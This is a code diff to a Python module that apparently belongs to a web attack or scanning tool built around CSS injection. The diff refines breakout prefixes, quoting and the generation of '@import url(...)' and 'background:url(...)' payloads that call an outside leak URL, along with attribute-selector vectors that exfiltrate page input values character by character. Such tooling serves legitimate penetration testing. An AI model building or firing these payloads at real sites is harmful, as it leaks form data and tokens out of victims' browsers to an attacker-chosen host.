@@ -49,9 +49,17 @@ class CssVector:
 
 
 def surface(ctx):
-    """Return css_inline / css_block for a css context, else ''."""
+    """Return css_inline / css_block for a css context, else ''.
+
+    The enriched ctx built by xf_points.css_reflection_kind carries an explicit
+    ``css_kind`` that reflects where the token actually sits (raw content of the
+    <style> element vs a style="" attribute). Fall back to the heuristic when
+    that field is absent (older callers).
+    """
     if not ctx or (ctx.get("context") or "") != "css":
         return ""
+    if ctx.get("css_kind") in ("block", "inline"):
+        return "css_" + ctx["css_kind"]
     if (ctx.get("tag") or "").lower() == "style" and not (ctx.get("attr") or ""):
         return "css_block"
     return "css_inline"
@@ -89,38 +97,73 @@ def _leak_url(base, token, char):
 
 
 def breakout_for(kind, ctx=None):
-    """Prefixes that re-open a valid CSS context before injecting a rule."""
+    """Prefixes that re-open a valid CSS context before injecting a rule.
+
+    position():
+      raw     bare CSS text (a selector/rule slot)            -> no prefix
+      comment the reflection sits inside a /* ... */ comment  -> close it
+      value   the reflection sits inside a declaration value  -> end the
+              declaration (``;``) so a fresh declaration can be injected.
+              A style attribute is *always* a declaration block, so inline
+              reflections are value position even when empty (``;`` is a
+              no-op on an empty attribute).
+    """
     ctx = ctx or {}
-    if kind == "block":
-        if ctx.get("in_comment"):
-            return ["*/"]
-        return [""]
-    if kind == "inline":
-        if ctx.get("in_value"):
-            return [";"]
-        return [""]
+    if ctx.get("in_comment"):
+        return ["*/"]
+    if ctx.get("in_value") or kind == "inline":
+        return [";"]
     return [""]
 
 
-def fetch_vectors(kind, base, token):
-    """Shape import and shape fetch vectors for a block/inline reflection."""
+def position(ctx, kind):
+    """CSS injection position: 'raw' | 'comment' | 'value'."""
+    ctx = ctx or {}
+    if ctx.get("in_comment"):
+        return "comment"
+    if ctx.get("in_value") or kind == "inline":
+        return "value"
+    return "raw"
+
+
+def _url_quote(ctx):
+    """Quote char for url() that cannot collide with the surrounding context.
+
+    A ``style="..."`` attribute is delimited by the same quote character that
+    the declaration may use: ``style="color:;background:url("oob")"`` truncates
+    at the second ``"``. Use the opposite quote inside url() for attributes;
+    bare CSS text (raw block) has no outer quote, so double quotes are safe.
+    """
+    if (ctx or {}).get("quote") == "single":
+        return '"'
+    if (ctx or {}).get("quote") == "double":
+        return "'"
+    return '"'
+
+
+def fetch_vectors(kind, base, token, ctx=None):
+    """Vectors valid for a position: @import needs rule level, a declaration
+    (background:url) works even inside a declaration value."""
+    ctx = ctx or {}
     probe = _leak_url(base, token, "x")
-    # A leading ';' terminates any existing declaration in a style attribute
-    # and is ignored when the attribute is empty, so it is safe for both.
-    prefix = ";" if kind == "inline" else breakout_for(kind, {})[0]
-    if kind == "inline":
-        return [
+    q = _url_quote(ctx)
+    prefix = breakout_for(kind, ctx)[0]
+    vectors = []
+    if position(ctx, kind) != "value":
+        vectors.append(
             CssVector("import", "import", '%s@import url("%s");' % (prefix, probe),
-                      base, token, kind=kind),
-            CssVector("fetch", "fetch-bg", '%sbackground:url("%s")' % (prefix, probe),
-                      base, token, kind=kind),
-        ]
-    return [
-        CssVector("import", "import", '%s@import url("%s");' % (prefix, probe),
-                  base, token, kind=kind),
-        CssVector("fetch", "fetch-bg", '%sbody{background:url("%s")}' % (prefix, probe),
-                  base, token, kind=kind),
-    ]
+                      base, token, kind=kind))
+        vectors.append(
+            CssVector("fetch", "fetch-bg", '%sbody{background:url(%s%s%s)}'
+                      % (prefix, q, probe, q), base, token, kind=kind))
+    else:
+        # Inside a declaration value only a bare declaration is valid CSS;
+        # wrapping it in body{...} nests a rule inside a rule and is dropped
+        # by real renderers.
+        vectors.append(
+            CssVector("fetch", "fetch-bg", '%sbackground:url(%s%s%s)'
+                      % (prefix, q, probe, q), base, token, kind=kind))
+    return vectors
 
 
 def selector_vector(target, base, token, charset="abcdefgh", kind="block"):
@@ -246,8 +289,8 @@ def deliver(point, opts, state, result, ctx, csp_info=None, send_fn=None,
     chars = max(1, int(getattr(opts, "css_exfil_chars", 8) or 8))
     target_name = str(getattr(opts, "css_selector_target", "") or "")
 
-    vectors = fetch_vectors(kind, base, token)
-    if target_name:
+    vectors = fetch_vectors(kind, base, token, ctx)
+    if target_name and position(ctx, kind) != "value":
         target = {"tag": target_name, "name": "", "id": "", "attr": "value"}
         # A bare tag selector is valid; try a name selector only when the
         # operator passed something that looks like a field name.
@@ -257,6 +300,11 @@ def deliver(point, opts, state, result, ctx, csp_info=None, send_fn=None,
         vectors.extend(selector_vectors(target, base, token, chars, kind))
 
     def shape_ok(vector):
+        pos = position(ctx, kind)
+        if vector.shape == "selector" and pos == "value":
+            return False  # a selector rule cannot live inside a declaration
+        if vector.shape == "import" and pos == "value":
+            return False  # @import is invalid inside a rule/declaration block
         shapes = feasible.get("shapes")
         if shapes is not None:
             return vector.shape in shapes
